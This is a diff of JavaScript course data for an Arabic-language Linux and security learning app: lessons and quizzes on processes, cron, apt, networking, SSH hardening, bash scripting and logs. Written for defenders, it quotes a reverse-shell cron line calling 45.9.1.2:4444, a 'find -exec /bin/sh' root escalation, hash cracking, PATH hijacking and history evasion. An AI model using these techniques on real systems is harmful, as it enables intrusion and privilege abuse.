+{t:'tf',q:'Sticky bit على /tmp يمنع المستخدمين من حذف ملفات غيرهم.',a:true,e:'الحرف t في آخر الصلاحيات.'},
+{t:'tf',q:'chmod 777 حل آمن لمشاكل الصلاحيات.',a:false,e:'يمنح الجميع الكتابة، وهذه ثغرة.'},
+{t:'ord',q:'رتّب الحقول في سطر /etc/passwd',o:['اسم المستخدم','x','UID','GID','الوصف','المجلد الشخصي','الـ Shell'],e:'سبعة حقول بينها نقطتان.'},
+{sc:1,q:'وجدت أن sudo -l يسمح لك بتشغيل /usr/bin/find كـ root بلا كلمة مرور. كمدافع ماذا تستنتج؟',o:['لا مشكلة','ثغرة رفع صلاحيات؛ find يستطيع تنفيذ أوامر (-exec) فيجب إزالة هذا الإذن','يجب حذف find','يجب إعطاء 777'],a:1,e:'find -exec /bin/sh ينتج طرفية root. راجع GTFOBins.'},
+['أي أمر يعدل ملف sudoers بأمان؟',['nano /etc/sudoers','visudo','cat /etc/sudoers','chmod sudoers'],1,'visudo يتحقق من الصيغة قبل الحفظ.'],
+['أداة لكسر هاشات /etc/shadow:',['John the Ripper','Wireshark','nano','ping'],0,'John وHashcat لكسر الهاش.']]},
+
+{id:'procs',t:'العمليات والخدمات والجدولة',sub:'ما العملية وPID، ps وtop وhtop، الإشارات وkill، الخلفية، systemd والخدمات، cron، ومراحل الإقلاع.',vids:V('linux',[10,11],'لينكس الحلقة'),
+pages:[
+{h:'ما هي العملية Process؟',b:`<p>كل برنامج يعمل الآن هو <b>عملية<\/b> لها رقم <b>PID<\/b> ومالك وأب (PPID). أول عملية في النظام هي <b>systemd<\/b> ورقمها 1، ومنها تتفرع كل العمليات.<\/p>
+${sh([['ps aux | head -4','USER  PID %CPU %MEM COMMAND\nroot    1  0.0  0.3 /sbin/init\nroot  512  0.0  0.1 /usr/sbin/sshd -D\nwww-data 880 0.2 1.1 apache2'],['ps -ef --forest | grep apache','']])}
+${cmp(['العمود','المعنى'],[['USER','من يملك العملية؛ عملية root مخترقة أخطر بكثير'],['PID','رقمها'],['%CPU %MEM','استهلاك الموارد؛ ارتفاع مفاجئ قد يعني منقّب عملات خبيث'],['COMMAND','الأمر الذي شغّلها']])}`},
+{h:'المراقبة الحية: top و htop',b:`${fig('htop','htop: مراقبة المعالج والذاكرة والعمليات لحظياً')}
+<p><code>top<\/code> موجود دائماً، و<code>htop<\/code> أجمل وأسهل (ثبّته بـ apt). رتّب حسب CPU لتكشف العملية المستهلكة.<\/p>
+${tip('في تحقيق الحوادث: عملية باسم غريب مثل kworkerds أو اسم يشبه عملية نظام لكن من مجلد /tmp = علامة خطر.')}
+${sh([['ls -l /proc/4242/exe','lrwxrwxrwx root root /proc/4242/exe -> /tmp/.x/kworkerds (deleted)']])}
+<p>هنا ملف البرنامج نفسه حُذف بعد تشغيله ليخفي أثره، لكنه ما زال يعمل! المجلد <code>/proc/PID<\/code> يكشف كل شيء عن العملية.<\/p>`},
+{h:'الإشارات و kill',b:`${cmp(['الإشارة','الرقم','المعنى'],[['SIGTERM','15','اطلب الإنهاء بلطف (الافتراضي)'],['SIGKILL','9','أنهِ فوراً بلا نقاش'],['SIGHUP','1','أعد قراءة الإعدادات'],['SIGINT','2','ما يرسله Ctrl+C'],['SIGSTOP','19','جمّد العملية (Ctrl+Z يرسل SIGTSTP)']])}
+${sh([['kill 4242',''],['kill -9 4242',''],['pkill -f kworkerds',''],['killall firefox','']])}
+<p>تشغيل في الخلفية: أضف <code>&<\/code> في آخر الأمر. <code>jobs<\/code> يعرضها، <code>fg<\/code> يعيدها للأمام، <code>bg<\/code> يكملها في الخلفية. و<code>nohup<\/code> يبقيها تعمل بعد خروجك.<\/p>`},
+{h:'الخدمات مع systemd',b:`${dg(SVG_BOOT,'مراحل إقلاع لينكس حتى شاشة الدخول')}
+<p><b>الخدمة Service / Daemon<\/b> عملية تعمل في الخلفية دائماً مثل sshd وapache2. يديرها <b>systemd<\/b> بأمر <code>systemctl<\/code>:<\/p>
+${sh([['systemctl status ssh','● ssh.service - OpenBSD Secure Shell server\n   Active: active (running)'],['sudo systemctl start apache2',''],['sudo systemctl enable ssh',''],['sudo systemctl disable --now telnet',''],['systemctl list-units --type=service --state=running','']])}
+${cmp(['الأمر','الأثر'],[['start / stop','شغّل / أوقف الآن'],['restart','أعد التشغيل'],['enable / disable','شغّلها تلقائياً مع الإقلاع أو لا'],['status','الحالة وآخر سجلاتها']])}
+<p>السجلات: <code>journalctl -u ssh<\/code> لخدمة محددة، و<code>journalctl -f<\/code> للمتابعة الحية.<\/p>
+${tip('مبدأ أمني: عطّل كل خدمة لا تحتاجها. كل خدمة تعمل = باب إضافي للمهاجم.')}`},
+{h:'الجدولة مع cron',b:`<p><b>cron<\/b> ينفذ أوامر في أوقات محددة. كل سطر في الجدول (crontab) فيه خمسة حقول للوقت ثم الأمر:<\/p>
+<pre>دقيقة ساعة يوم-الشهر شهر يوم-الأسبوع  الأمر
+30    2    *         *    *            /home/ali/backup.sh<\/pre>
+<p>المثال يعني: كل يوم الساعة 2:30 فجراً.<\/p>
+${cmp(['التعبير','المعنى'],[['*/5 * * * *','كل 5 دقائق'],['0 9 * * 1','كل اثنين 9 صباحاً'],['@reboot','عند كل إقلاع']])}
+${sh([['crontab -l',''],['crontab -e',''],['cat /etc/crontab','']])}
+${warn('المهاجم يحب cron لـ«الاستمرارية Persistence»: يضيف سطراً يعيد تشغيل بابه الخلفي كل دقيقة. وإذا شغّل root سكربتاً قابلاً للكتابة من الجميع، يعدّله المهاجم ليحصل على root. افحص crontab وملفات /etc/cron.* دائماً.')}`}],
+bank:[
+['ما PID العملية الأولى systemd؟',['0','1','100','1000'],1,'كل العمليات تتفرع منها.'],
+['أي إشارة تنهي العملية فوراً دون أن تستطيع رفضها؟',['SIGTERM 15','SIGKILL 9','SIGHUP 1','SIGINT 2'],1,'kill -9.'],
+['ما الذي يرسله Ctrl+C؟',['SIGKILL','SIGINT','SIGHUP','SIGSTOP'],1,'إشارة المقاطعة.'],
+['لتشغيل خدمة ssh تلقائياً مع كل إقلاع:',['systemctl start ssh','systemctl enable ssh','systemctl status ssh','kill ssh'],1,'enable للإقلاع، start للآن.'],
+['لعرض سجلات خدمة معينة في systemd:',['journalctl -u اسم_الخدمة','cat /proc','top','crontab -l'],0,'journalctl -u.'],
+['ماذا يعني */5 * * * * في cron؟',['كل 5 ساعات','كل 5 دقائق','كل 5 أيام','5 مرات فقط'],1,'الحقل الأول للدقائق.'],
+['لماذا يستخدم المهاجمون cron؟',['لتسريع النظام','للاستمرارية Persistence وإعادة تشغيل أدواتهم','لحذف السجلات فقط','لا يستخدمونه'],1,'مهمة مجدولة تعيد الباب الخلفي.'],
+['عملية من /tmp تستهلك 99% من المعالج غالباً:',['تحديث للنظام','منقّب عملات خبيث أو أداة مهاجم','عادي جداً','الواجهة الرسومية'],1,'علامة اختراق كلاسيكية.'],
+{t:'in',q:'اكتب الأمر الذي ينهي العملية 1337 فوراً',a:['kill -9 1337','kill -KILL 1337','kill -SIGKILL 1337'],ph:'kill ...',e:'SIGKILL رقمها 9.'},
+{t:'in',q:'اكتب الأمر الذي يعدّل جدول cron للمستخدم الحالي',a:['crontab -e'],ph:'crontab ...',e:'-e للتعديل و-l للعرض.'},
+{t:'tf',q:'إضافة & في آخر الأمر تشغله في الخلفية.',a:true,e:'ثم jobs وfg وbg.'},
+{t:'tf',q:'تشغيل أكبر عدد ممكن من الخدمات يزيد الأمان.',a:false,e:'كل خدمة سطح هجوم إضافي.'},
+{t:'ord',q:'رتّب مراحل إقلاع لينكس',o:['BIOS/UEFI','GRUB','Kernel','systemd','تسجيل الدخول'],e:'من العتاد إلى شاشة الدخول.'},
+{sc:1,q:'وجدت سطراً في crontab للمستخدم www-data: * * * * * bash -i >& /dev/tcp/45.9.1.2/4444 0>&1. ما هذا؟',o:['نسخ احتياطي','اتصال عكسي Reverse Shell يعود للمهاجم كل دقيقة','تحديث تلقائي','مزامنة وقت'],a:1,e:'باب خلفي بالاستمرارية. احذفه وحقق كيف دخل المهاجم.'},
+['أي أمر يعرض شجرة العمليات مع آبائها؟',['ps -ef --forest','ls -R','cd /proc','kill -l'],0,'--forest يرسم الشجرة.']]},
+
+{id:'pkgnet',t:'الحزم والشبكات في لينكس',sub:'apt والمستودعات، تثبيت الأدوات، أوامر الشبكة ip وss وping وcurl، الملفات hosts وresolv.conf، وSSH.',vids:V('linux',[12,13],'لينكس الحلقة'),
+pages:[
+{h:'مدير الحزم apt',b:`<p>بدل تحميل البرامج من مواقع عشوائية، لينكس يثبتها من <b>مستودعات Repositories<\/b> موقّعة رقمياً. هذا أكثر أماناً بكثير.<\/p>
+${sh([['sudo apt update','Hit:1 http://http.kali.org/kali kali-rolling InRelease'],['sudo apt upgrade',''],['sudo apt install nmap htop',''],['apt search wordlist',''],['sudo apt remove --purge telnet',''],['dpkg -l | grep ssh','']])}
+${cmp(['الأمر','الوظيفة'],[['update','حدّث قائمة الحزم المتاحة (لا يثبت شيئاً)'],['upgrade','رقِّ الحزم المثبتة لآخر نسخة'],['install','ثبّت'],['remove --purge','أزل مع الإعدادات'],['autoremove','أزل الحزم غير المستخدمة']])}
+<p>المستودعات مكتوبة في <code>/etc/apt/sources.list<\/code>. وأحياناً تثبّت أدوات من GitHub بـ <code>git clone<\/code> أو من بايثون بـ <code>pip<\/code>.<\/p>
+${warn('التحديثات هي أهم دفاع: أغلب الاختراقات تستغل ثغرات لها تحديث منذ شهور. sudo apt update && sudo apt upgrade بانتظام.')}`},
+{h:'اعرف شبكتك: ip و ss',b:`${sh([['ip a','2: eth0: <UP> mtu 1500\n    inet 192.168.1.15/24 brd 192.168.1.255\n    link/ether 08:00:27:aa:bb:cc'],['ip route','default via 192.168.1.1 dev eth0'],['ss -tulpn','Netid State  Local Address:Port  Process\ntcp   LISTEN 0.0.0.0:22          sshd\ntcp   LISTEN 127.0.0.1:3306      mysqld']])}
+${cmp(['الأمر','يعرض'],[['ip a','العناوين IP وMAC لكل بطاقة (البديل الحديث لـ ifconfig)'],['ip route','جدول التوجيه والبوابة الافتراضية'],['ss -tulpn','المنافذ المفتوحة والبرامج المستمعة (البديل الحديث لـ netstat)'],['ip neigh','جدول ARP: الأجهزة المجاورة']])}
+<p>في المثال: SSH يستمع على كل الواجهات <code>0.0.0.0<\/code> فهو مكشوف للشبكة، بينما MySQL على <code>127.0.0.1<\/code> فقط، أي لا يصله أحد من الخارج. هذا هو الإعداد الآمن.<\/p>`},
+{h:'اختبار الاتصال: ping و traceroute و DNS',b:`${sh([['ping -c 3 8.8.8.8','64 bytes from 8.8.8.8: icmp_seq=1 ttl=117 time=24.1 ms'],['traceroute google.com',' 1  192.168.1.1  1.2 ms\n 2  10.20.0.1    8.4 ms'],['dig +short example.com','93.184.215.14'],['nslookup example.com','']])}
+${cmp(['الملف','الدور'],[['/etc/hosts','ربط اسم بـ IP يدوياً، ويُقرأ قبل DNS'],['/etc/resolv.conf','عنوان خادم DNS'],['/etc/hostname','اسم الجهاز']])}
+${warn('برمجيات خبيثة تعدّل /etc/hosts لتوجّه اسم بنكك إلى موقع مزيف. افحص هذا الملف إذا شككت.')}`},
+{h:'نقل البيانات: curl و wget',b:`${sh([['curl -I https://example.com','HTTP/2 200\nserver: ECAcc\ncontent-type: text/html'],['wget https://example.com/tool.tar.gz',''],['curl -s ipinfo.io/ip','']])}
+<p><code>curl<\/code> يرسل أي طلب HTTP ويعرض الرد؛ ستستخدمه كثيراً في اختبار مواقع الويب. <code>-I<\/code> للترويسات فقط، <code>-X POST -d<\/code> لإرسال بيانات.<\/p>
+${tip('في الاختبارات، المهاجم ينقل أدواته بسيرفر بسيط: python3 -m http.server 8000 على جهازه، ثم wget من الضحية.')}`},
+{h:'SSH: التحكم الآمن عن بعد',b:`${sh([['ssh ali@192.168.1.20',"ali@192.168.1.20's password:"],['ssh-keygen -t ed25519','Your identification has been saved in ~/.ssh/id_ed25519'],['ssh-copy-id ali@192.168.1.20',''],['scp report.pdf ali@192.168.1.20:/tmp/','']])}
+<p><b>المفتاح العام<\/b> id_ed25519.pub يوضع في الخادم داخل <code>~/.ssh/authorized_keys<\/code>، و<b>المفتاح الخاص<\/b> يبقى عندك بصلاحية 600 ولا يُرسل أبداً.<\/p>
+${cmp(['تقوية SSH في /etc/ssh/sshd_config','لماذا؟'],[['PermitRootLogin no','لا دخول مباشر كـ root'],['PasswordAuthentication no','مفاتيح فقط؛ ينهي هجمات تخمين كلمات المرور'],['تثبيت fail2ban','يحظر IP بعد محاولات فاشلة متكررة'],['AllowUsers ali','حدد من يدخل']])}`}],
+bank:[
+['ما الفرق بين apt update و apt upgrade؟',['لا فرق','update يحدّث القائمة، وupgrade يرقّي الحزم فعلاً','upgrade يحذف الحزم','update يثبت برامج جديدة'],1,'نفذهما معاً بالترتيب.'],
+['أي أمر يعرض المنافذ المفتوحة والبرامج المستمعة؟',['ip route','ss -tulpn','ping','dig'],1,'ss الحديث بدل netstat.'],
+['خدمة تستمع على 127.0.0.1:3306 تعني:',['مكشوفة للإنترنت','لا يصلها إلا الجهاز نفسه','معطلة','تعمل على IPv6 فقط'],1,'localhost فقط.'],
+['أي ملف يُقرأ قبل DNS لربط الأسماء بالعناوين؟',['/etc/hosts','/etc/passwd','/etc/shadow','/etc/crontab'],0,'لذا تستهدفه البرمجيات الخبيثة.'],
+['أين يوضع المفتاح العام في الخادم لتسجيل الدخول بالمفاتيح؟',['~/.ssh/authorized_keys','/etc/shadow','/tmp','/var/log'],0,'ويبقى الخاص عندك.'],
+['أي إعداد يمنع دخول root مباشرة عبر SSH؟',['PermitRootLogin no','Port 22','UsePAM yes','X11Forwarding yes'],0,'في sshd_config.'],
+['أداة تحظر العناوين التي تكرر محاولات الدخول الفاشلة:',['fail2ban','htop','nano','curl'],0,'تقرأ السجلات وتحظر بالجدار الناري.'],
+['البديل الحديث لـ ifconfig:',['ip a','ls','ps','top'],0,'من حزمة iproute2.'],
+{t:'in',q:'اكتب الأمر الذي ينشئ زوج مفاتيح SSH حديث من نوع ed25519',a:['ssh-keygen -t ed25519'],ph:'ssh-keygen ...',e:'ed25519 أسرع وأقوى من RSA القديم.'},
+{t:'in',q:'اكتب أمر بايثون الذي يشغّل خادم ويب بسيط على المنفذ 8000',a:['python3 -m http.server 8000','python -m http.server 8000'],ph:'python3 -m ...',e:'مفيد لنقل الملفات في المختبر.'},
+{t:'tf',q:'التثبيت من المستودعات الرسمية أكثر أماناً من تحميل البرامج من مواقع عشوائية.',a:true,e:'الحزم موقعة رقمياً.'},
+{t:'tf',q:'المفتاح الخاص لـ SSH يجب أن يكون بصلاحية 777.',a:false,e:'600، وإلا يرفضه SSH نفسه.'},
+{t:'ord',q:'رتّب خطوات إعداد الدخول بالمفاتيح',o:['ssh-keygen على جهازك','ssh-copy-id للخادم','ssh للدخول بالمفتاح','PasswordAuthentication no في الخادم'],e:'لا تعطل كلمات المرور قبل أن تتأكد أن المفتاح يعمل.'},
+{sc:1,q:'خادمك يُظهر آلاف أسطر «Failed password for root» من عناوين مختلفة. أفضل حل؟',o:['تجاهل الأمر','الدخول بالمفاتيح فقط، تعطيل دخول root، وتثبيت fail2ban','فتح منافذ إضافية','حذف السجلات'],a:1,e:'هجوم تخمين آلي؛ امنعه من الجذور.'},
+['أي أمر يعرض البوابة الافتراضية Default Gateway؟',['ip route','ss -l','dig','whoami'],0,'default via ...']]},
+
+{id:'script',t:'سكربتات bash، السجلات، ولينكس للمخترقين',sub:'متغيرات البيئة وPATH، كتابة سكربتات bash بالشروط والحلقات، الضغط والأرشفة، السجلات، والتخفي والخصوصية من كتاب Linux Basics for Hackers.',vids:V('linux',[14,22],'لينكس الحلقة'),
+pages:[
+{h:'متغيرات البيئة و PATH',b:`${fig('bash','شعار GNU Bash')}
+${sh([['echo $HOME','/home/kali'],['echo $PATH','/usr/local/bin:/usr/bin:/bin'],['env | head -3',''],['export TARGET=10.10.10.5',''],['echo $TARGET','10.10.10.5']])}
+<p><b>PATH<\/b> قائمة مجلدات يبحث فيها النظام عن الأوامر بالترتيب. لهذا تكتب <code>ls<\/code> لا <code>/usr/bin/ls<\/code>.<\/p>
+${warn('لو أضاف أحد «.» أو /tmp في بداية PATH، يستطيع المهاجم وضع برنامج مزيف باسم ls هناك فيُنفَّذ بدل الحقيقي. هذه تقنية PATH Hijacking لرفع الصلاحيات.')}
+<p>لجعل المتغير دائماً ضعه في <code>~/.bashrc<\/code>، والاختصارات: <code>alias ll='ls -la'<\/code>.<\/p>`},
+{h:'أول سكربت bash',b:`<p>السكربت ملف نصي فيه أوامر تُنفذ بالترتيب. السطر الأول <b>Shebang<\/b> يحدد المفسر:<\/p>
+<pre>#!/bin/bash
+# فاحص بسيط: هل الأجهزة تعمل؟
+for ip in 192.168.1.{1..5}; do
+  if ping -c1 -W1 "$ip" &gt; /dev/null; then
+    echo "[+] $ip يعمل"
+  else
+    echo "[-] $ip لا يرد"
+  fi
+done<\/pre>
+${sh([['chmod +x sweep.sh',''],['./sweep.sh','[+] 192.168.1.1 يعمل\n[-] 192.168.1.2 لا يرد']])}
+${cmp(['العنصر','الصيغة'],[['متغير','name="ali" ثم $name (بلا مسافات حول =)'],['مدخل','read -p "IP: " ip'],['وسائط السكربت','$1 الأول، $# عددها، $@ كلها'],['شرط','if [ -f file ]; then ... fi'],['حلقة','for x in ...; do ... done'],['نتيجة آخر أمر','$? (0 يعني نجح)']])}`},
+{h:'الضغط والأرشفة',b:`${sh([['tar -czvf backup.tar.gz /home/ali/docs',''],['tar -xzvf backup.tar.gz',''],['zip -r site.zip /var/www',''],['unzip site.zip',''],['gunzip rockyou.txt.gz','']])}
+${cmp(['الخيار في tar','المعنى'],[['c','أنشئ Create'],['x','استخرج eXtract'],['z','اضغط بـ gzip'],['v','اعرض التفاصيل'],['f','اسم الملف (دائماً آخر خيار)']])}
+${tip('قائمة كلمات المرور الشهيرة rockyou.txt موجودة مضغوطة في Kali داخل /usr/share/wordlists/. فكّها بـ gunzip.')}`},
+{h:'السجلات: ذاكرة النظام',b:`${cmp(['السجل','ماذا يسجل؟'],[['/var/log/auth.log','الدخول وsudo وSSH (secure في عائلة Red Hat)'],['/var/log/syslog','رسائل النظام العامة'],['/var/log/apache2/access.log','كل طلب لموقع الويب'],['/var/log/kern.log','رسائل النواة'],['~/.bash_history','الأوامر التي كتبها المستخدم'],['last / lastb','آخر عمليات دخول ناجحة / فاشلة']])}
+${sh([['last -5','ali   pts/0  192.168.1.9  Sun Dec 7 10:02   still logged in'],['grep "Accepted" /var/log/auth.log | tail -2','Accepted publickey for ali from 192.168.1.9']])}
+<p><b>rsyslog<\/b> يجمع السجلات، و<b>logrotate<\/b> يدوّرها ويضغطها كي لا تملأ القرص.<\/p>
+${warn('المهاجم يحاول مسح أثره: حذف السجلات أو .bash_history أو تعطيله بـ unset HISTFILE. لذلك ترسل المؤسسات السجلات فوراً لخادم مركزي SIEM لا يصل إليه المهاجم.')}`},
+{h:'الخصوصية والتخفي (من منظور المدافع)',b:`<p>كتاب <b>Linux Basics for Hackers<\/b> يشرح كيف يخفي المختبرون هويتهم. افهمها لتعرف ما تواجهه:<\/p>
+${cmp(['التقنية','الفكرة','حدودها'],[['Tor','يمرر اتصالك عبر 3 عُقد مشفرة','عقدة الخروج ترى غير المشفر'],['Proxychains','يمرر أي أداة عبر سلسلة بروكسيات','بطيء، والبروكسي قد يسجل'],['VPN','نفق مشفر لمزود واحد','المزود يرى كل شيء'],['تغيير MAC','macchanger يغير العنوان الفيزيائي','يعمل داخل الشبكة المحلية فقط']])}
+${note('القاعدة الأخلاقية: هذه الأدوات للخصوصية واختبارات مصرح بها فقط. أي اختبار بلا إذن مكتوب جريمة، والتخفي لا يجعلها قانونية.')}`},
+{h:'ماذا بعد؟ خطة التمرين',b:`${fig('rpi','Raspberry Pi: حاسوب صغير بلينكس، مثالي لمختبرك المنزلي')}
+${steps(['أكمل معمل الطرفية في قسم «التدريب» داخل التطبيق.','العب OverTheWire Bandit حتى المستوى 15 على الأقل، واكتب حل كل مستوى.','اكتب سكربت bash يلخص auth.log: عدد المحاولات الفاشلة وأكثر 5 عناوين.','ثبّت خادم Ubuntu في VirtualBox وقوِّ SSH فيه بالمفاتيح وfail2ban.','جرّب غرف TryHackMe الخاصة بلينكس (Linux Fundamentals 1-3).'])}`}],
+bank:[
+['ماذا يحتوي المتغير PATH؟',['كلمة مرور المستخدم','قائمة المجلدات التي يُبحث فيها عن الأوامر','اسم الجهاز','عنوان IP'],1,'لهذا تكتب ls دون مساره.'],
+['ما فائدة السطر #!/bin/bash في أول السكربت؟',['تعليق عادي','يحدد المفسر الذي يشغل السكربت','يجعل الملف مخفياً','يحذف السكربت بعد التشغيل'],1,'يسمى Shebang.'],
+['كيف تشغّل سكربت sweep.sh في المجلد الحالي بعد chmod +x؟',['sweep.sh','./sweep.sh','run sweep.sh','cd sweep.sh'],1,'./ لأن المجلد الحالي ليس في PATH.'],
+['ماذا يعني $? بعد تنفيذ أمر؟',['اسم الأمر','رمز نجاح آخر أمر؛ 0 يعني نجح','عدد الوسائط','رقم العملية'],1,'رمز الخروج Exit Code.'],
+['في tar -czvf، الحرف z يعني:',['استخرج','اضغط بـ gzip','احذف','انقل'],1,'c إنشاء، x استخراج، z gzip.'],
+['أين تُسجل عمليات sudo وSSH في Debian/Ubuntu؟',['/var/log/auth.log','/etc/hosts','/tmp/log','/home/log'],0,'auth.log هو كنز المحقق.'],
+['لماذا ترسل المؤسسات السجلات لخادم مركزي SIEM؟',['لتوفير المساحة فقط','كي لا يستطيع المهاجم مسحها بعد الاختراق ولتحليلها مجتمعة','لتسريع الإنترنت','لا ترسلها'],1,'السجل المحلي يمكن العبث به.'],
+['أي أمر يعرض آخر عمليات الدخول الناجحة؟',['last','lastb','who -b','uptime'],0,'lastb للفاشلة.'],
+{t:'in',q:'اكتب الأمر الذي يستخرج الأرشيف data.tar.gz',a:['tar -xzvf data.tar.gz','tar xzvf data.tar.gz','tar -xzf data.tar.gz','tar -xvzf data.tar.gz','tar xzf data.tar.gz'],ph:'tar ...',e:'x للاستخراج.'},
+{t:'in',q:'اكتب اسم المتغير الذي يحتوي مجلدك الشخصي (بدون $)',a:['HOME'],ph:'اسم المتغير',e:'echo $HOME.'},
+{t:'tf',q:'في bash يجب ألا توجد مسافات حول = عند تعريف المتغير.',a:true,e:'name="ali" صحيح، name = "ali" خطأ.'},
+{t:'tf',q:'استخدام Tor يجعل أي اختبار اختراق قانونياً.',a:false,e:'الإذن المكتوب وحده يجعله قانونياً.'},
+{t:'ord',q:'رتّب خطوات كتابة سكربت وتشغيله',o:['اكتب السكربت بمحرر nano','أضف #!/bin/bash في أوله','chmod +x للسكربت','شغّله بـ ./'],e:'بدون صلاحية التنفيذ لن يعمل.'},
+{sc:1,q:'وجدت ملف .bash_history لمستخدم مخترق فارغاً تماماً و unset HISTFILE في .bashrc. ماذا يعني؟',o:['عادي','محاولة متعمدة لإخفاء الأوامر؛ اعتمد على السجلات المركزية وauditd','المستخدم لم يكتب أي أمر','خطأ في القرص'],a:1,e:'مكافحة الأدلة Anti-forensics.'},
+['أين توجد قائمة rockyou في Kali؟',['/usr/share/wordlists/','/etc/rockyou','/root/','/var/log/'],0,'مضغوطة بـ gzip.'],
+['ماذا يفعل proxychains؟',['يسرّع الإنترنت','يمرر اتصال أي أداة عبر سلسلة بروكسيات','يشفر القرص','يحذف السجلات'],1,'لكل أداة تدعم TCP.']]}
+];
+// ================= v2.1: البرمجة (بايثون) بالتفصيل =================
+const py=(code,out)=>`<pre class="pyc">${code}<\/pre>${out?`<pre class="pyo">${out}<\/pre>`:''}`;
+const SVG_VAR=`<svg viewBox="0 0 360 120" font-family="JetBrains Mono,monospace" font-size="12" text-anchor="middle">
+${[['name','"Ali"','str','#4c8dff'],['age','19','int','#17b890'],['gpa','3.7','float','#7a5cff'],['admin','False','bool','#e94f64']].map(([n,v,t,c],i)=>`<rect x="${8+i*88}" y="34" width="80" height="50" rx="10" fill="#fff" stroke="${c}" stroke-width="3"/><text x="${48+i*88}" y="64" font-size="14">${v}<\/text><rect x="${18+i*88}" y="20" width="60" height="22" rx="6" fill="${c}"/><text x="${48+i*88}" y="35" fill="#fff">${n}<\/text><text x="${48+i*88}" y="104" fill="#55716d">${t}<\/text>`).join('')}
+<\/svg>`;
+const SVG_IDX=`<svg viewBox="0 0 360 96" font-family="JetBrains Mono,monospace" font-size="13" text-anchor="middle">
+${'Python'.split('').map((ch,i)=>`<rect x="${42+i*46}" y="30" width="42" height="36" rx="6" fill="#e6f0ff" stroke="#4c8dff"/><text x="${63+i*46}" y="54" font-weight="700">${ch}<\/text><text x="${63+i*46}" y="22" fill="#17b890">${i}<\/text><text x="${63+i*46}" y="84" fill="#e94f64">${i-6}<\/text>`).join('')}
+<text x="20" y="22" fill="#17b890" font-size="10">موجب<\/text><text x="20" y="84" fill="#e94f64" font-size="10">سالب<\/text>
+<\/svg>`;
+const SVG_LOOP=`<svg viewBox="0 0 360 150" font-size="12" text-anchor="middle">
+<defs><marker id="la" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="6" markerHeight="6" orient="auto"><path d="M0 0L10 5L0 10z" fill="#55716d"/><\/marker><\/defs>
+<rect x="130" y="6" width="100" height="30" rx="8" fill="#55716d"/><text x="180" y="26" fill="#fff">البداية<\/text>
+<path d="M180 36 V52" stroke="#55716d" stroke-width="2.5" marker-end="url(#la)"/>
+<polygon points="180,56 250,82 180,108 110,82" fill="#ffd166"/><text x="180" y="86">الشرط صحيح؟<\/text>
+<path d="M250 82 H300 V118" stroke="#17b890" stroke-width="2.5" marker-end="url(#la)"/><text x="276" y="76" fill="#17b890">نعم<\/text>
+<rect x="258" y="120" width="90" height="26" rx="8" fill="#17b890"/><text x="303" y="138" fill="#fff">نفّذ الجسم<\/text>
+<path d="M258 133 H40 V82 H106" stroke="#17b890" stroke-width="2" stroke-dasharray="4 3" marker-end="url(#la)"/>
+<path d="M110 82 H70" stroke="#e94f64" stroke-width="2.5" marker-end="url(#la)" transform="translate(0,-30)"/>
+<text x="90" y="44" fill="#e94f64">لا: اخرج<\/text>
+<\/svg>`;
+
+MODS.programming=[
+{id:'py-start',t:'البداية: ما البرمجة ولماذا بايثون',sub:'كيف يفهم الحاسوب الكود، تثبيت بايثون والمحرر، أول برنامج، التعليقات، أنواع البيانات والمتغيرات.',vids:V('python',[1,10],'بايثون الحلقة'),
+pages:[
+{h:'ما هي البرمجة؟',b:`${figs(['punch','بطاقات مثقبة: هكذا كان الناس يبرمجون الحواسيب قديماً'],['eniac','ENIAC أحد أوائل الحواسيب الإلكترونية'])}
+<p>الحاسوب لا يفهم إلا <b>0 و1<\/b>. البرمجة هي كتابة تعليمات بلغة يفهمها الإنسان، ثم يحولها برنامج آخر إلى لغة الآلة.<\/p>
+${cmp(['النوع','كيف يعمل؟','أمثلة'],[['لغات مُترجمة Compiled','يتحول الكود كله لملف تنفيذي قبل التشغيل','C، C++، Go، Rust'],['لغات مُفسرة Interpreted','يقرأ المفسر الكود سطراً سطراً وينفذه','Python، JavaScript، Bash']])}
+<p>بايثون مفسرة، سهلة القراءة، ولها آلاف المكتبات الجاهزة. لهذا كُتبت بها أدوات أمنية شهيرة مثل <b>sqlmap<\/b> و<b>Impacket<\/b> و<b>Volatility<\/b>.<\/p>`},
+{h:'جهّز بيئتك',b:`${figs(['pylogo','شعار لغة Python'],['vscode','محرر Visual Studio Code'])}
+${steps(['حمّل Python 3 من python.org (في ويندوز فعّل خيار Add Python to PATH). في Kali وUbuntu موجودة مسبقاً.','ثبّت محرر VS Code وإضافة Python من Microsoft.','افتح الطرفية واكتب python3 --version للتأكد.','جرّب الوضع التفاعلي: اكتب python3 ثم 2+2 واضغط Enter. للخروج exit().'])}
+${tip('تستطيع أيضاً التجربة من الهاتف بتطبيقات مثل Pydroid، أو من المتصفح عبر Google Colab أو Jupyter.')}
+${fig('jupyter','Jupyter: دفاتر تفاعلية تجمع الكود والشرح والنتيجة')}`},
+{h:'أول برنامج والتعليقات',b:`${py(`# هذا تعليق: لا ينفذه بايثون، يكتبه المبرمج للشرح
+print("Hello, World!")
+print("مرحباً بك في درع")  # تعليق في آخر السطر
+"""
+نص متعدد الأسطر
+يُستخدم كتوثيق (Docstring)
+"""`,`Hello, World!
+مرحباً بك في درع`)}
+<p>قواعد مهمة في <b>الصياغة Syntax<\/b>:<\/p>
+<ul><li>بايثون حساسة لحالة الأحرف: <code>Print<\/code> خطأ و<code>print<\/code> صحيح.<\/li><li><b>المسافة البادئة Indentation<\/b> (4 مسافات) جزء من اللغة، وليست للتجميل.<\/li><li>النصوص بين علامتي تنصيص مفردة أو مزدوجة.<\/li><\/ul>
+${warn('أخطاء البداية الشائعة: نسيان القوس، خلط علامات التنصيص، أو مسافات بادئة غير منتظمة. اقرأ رسالة الخطأ: هي تخبرك برقم السطر ونوع المشكلة.')}`},
+{h:'أنواع البيانات',b:`${dg(SVG_VAR,'المتغير صندوق له اسم، بداخله قيمة من نوع معين')}
+${cmp(['النوع','مثال','الاستخدام'],[['str نص','"admin"','أسماء، كلمات مرور، روابط'],['int عدد صحيح','443','منافذ، أعداد'],['float عشري','3.14','نسب، قياسات'],['bool منطقي','True / False','نتيجة شرط'],['list قائمة','[22, 80, 443]','مجموعة عناصر قابلة للتعديل'],['dict قاموس','{"user": "ali"}','مفتاح ← قيمة'],['None','None','لا قيمة']])}
+${py(`print(type(443))
+print(type("443"))`,`&lt;class 'int'&gt;
+&lt;class 'str'&gt;`)}
+<p>لاحظ: <code>443<\/code> رقم و<code>"443"<\/code> نص، ولا يمكن جمعهما مباشرة.<\/p>`},
